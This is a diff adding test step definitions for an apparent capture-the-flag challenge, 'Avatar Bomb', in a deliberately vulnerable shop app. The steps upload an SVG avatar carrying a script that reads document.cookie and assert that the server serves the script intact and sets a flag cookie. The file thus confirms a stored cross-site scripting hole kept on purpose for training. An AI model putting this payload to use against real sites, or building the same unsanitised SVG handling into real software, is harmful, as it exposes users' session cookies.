@@ -116,3 +116,38 @@ Then('the scoreboard shows {string}', async function (text) {
   this.page = await this.client.get('/score-board');
   assert.ok(this.page.text.includes(text), `"${text}" not found`);
 });
+
+// Challenge 9 - Avatar Bomb
+async function uploadAvatar(client, baseUrl, svg) {
+  const fd = new FormData();
+  fd.append('avatar', new Blob([svg], { type: 'image/svg+xml' }), 'avatar.svg');
+  await fetch(`${baseUrl}/profile/avatar`, {
+    method: 'POST', redirect: 'manual', headers: { Cookie: client.cookieHeader() }, body: fd,
+  });
+}
+
+When('I upload an SVG avatar with a script', async function () {
+  await uploadAvatar(this.client, this.shop.url, '<svg xmlns="http://www.w3.org/2000/svg"><script>alert(document.cookie)</script></svg>');
+  this.avatarUrl = (await this.client.get('/profile')).text.match(/\/uploads\/[A-Za-z0-9._-]+/)[0];
+});
+
+When('I upload a plain avatar', async function () {
+  await uploadAvatar(this.client, this.shop.url, '<svg xmlns="http://www.w3.org/2000/svg"><rect width="10" height="10"/></svg>');
+});
+
+Then('my avatar is served as an SVG with its script', async function () {
+  const res = await fetch(`${this.shop.url}${this.avatarUrl}`);
+  assert.match(res.headers.get('content-type'), /image\/svg\+xml/);
+  assert.ok((await res.text()).includes('<script>'), 'the SVG script should be served intact');
+});
+
+Then('opening my avatar exposes the flag of challenge {int} in a cookie', async function (id) {
+  const res = await fetch(`${this.shop.url}${this.avatarUrl}`);
+  const cookie = res.headers.getSetCookie().find((x) => x.startsWith('cm_secret='));
+  assert.ok(cookie, 'cm_secret cookie should be set');
+  assert.equal(decodeURIComponent(cookie.split(';')[0].slice('cm_secret='.length)), flag(id));
+});
+
+Then('my profile shows an uploaded avatar', async function () {
+  assert.match((await this.client.get('/profile')).text, /\/uploads\//);
+});
